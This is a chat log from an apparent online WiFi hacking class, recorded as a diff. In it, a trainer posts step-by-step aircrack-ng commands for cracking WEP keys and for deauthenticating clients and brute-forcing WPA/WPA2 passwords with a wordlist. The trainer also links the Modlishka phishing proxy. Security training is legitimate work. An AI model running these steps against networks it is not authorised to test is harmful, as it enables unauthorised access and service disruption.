@@ -1,0 +1,34 @@
+00:18:37	Akshay Bide:	1
+00:18:42	sai karthik sastry guggilla:	1
+00:46:53	sai karthik sastry guggilla:	1
+00:46:53	subhani shaik:	Yes
+00:46:56	Akshay Bide:	1
+00:49:22	HS Trainer:	Best WiFi Adapters for Kali Linux to Buy in 2024 (stationx.net)
+00:53:02	subhani shaik:	Do we have a limit for wi-fi password size?
+00:53:58	subhani shaik:	Thank you sir
+01:13:01	HS Trainer:	Practical 1:Steps to break wep (wired equivalent privacy) security password  using air suite toolssudo airmon-ng start wlan0sudo airodump-ng --encrypt wep wlan0monsudo airodump-ng --bssid (mac address of target access point) -c (channel number) --write (outputfilename) wlan0monopen another terminal and type:sudo aircrack-ng outputfile.cap
+01:14:01	subhani shaik:	Anyone using WeP now a days?
+01:15:03	Shravan Kumar:	why some ISP providers still giving WEP? why they don't go for updated versions.
+01:17:02	Shravan Kumar:	oh my bad. thanks
+01:18:08	Akshay Bide:	1
+01:18:11	sai karthik sastry guggilla:	1
+01:38:22	Akshay Bide:	Did we lost sir?
+01:39:11	Mohammed Misbahuddin:	yes
+01:39:11	subhani shaik:	Yes
+01:39:12	Akshay Bide:	Yes
+01:45:11	HS Trainer:	Practical 2:Steps to break WPA (wifi protected access) V1,WPA2, WPA3 security password using bruteforce and dos attacksudo airmon-ng start wlan0sudo airodump-ng --encrypt wpa wlan0monsudo airodump-ng --bssid (mac address of target accessspoint) -c (channel number)  --write wpa --ivs wlan0monopen terminal 2 and type:sudo aireplay-ng -a (mac address of target accessspoint) -c (station mac address) --deauth 100 wlan0monsudo aircrack-ng -w /home/kali/Downloads/Top304Thousand-probable-v2.txt wpa-01.ivs
+02:08:56	subhani shaik:	What is a pin and password? Are both the same?
+02:10:38	subhani shaik:	Thank you sir.
+02:14:36	subhani shaik:	1 more
+02:14:55	Mohammed Misbahuddin:	anything which we can also do
+02:19:04	sai karthik sastry guggilla:	google dorking
+02:20:03	Mohammed Misbahuddin:	😂
+02:23:16	subhani shaik:	If possible, please send the steps to create a bootable pen drive.
+02:26:30	HS Trainer:	https://www.kali.org/docs/usb/live-usb-install-with-windows/
+02:27:07	subhani shaik:	Thank you sir.
+02:29:05	sai karthik sastry guggilla:	tomorrow
+02:29:09	Akshay Bide:	Today
+02:29:40	Mohammed Misbahuddin:	tomorrow sir
+02:31:32	HS Trainer:	2 minutes
+02:55:54	HS Trainer:	https://www.osboxes.org/raspbian/#raspbian-2022-07-01-vbox
+02:57:17	HS Trainer:	https://github.com/drk1wi/Modlishka
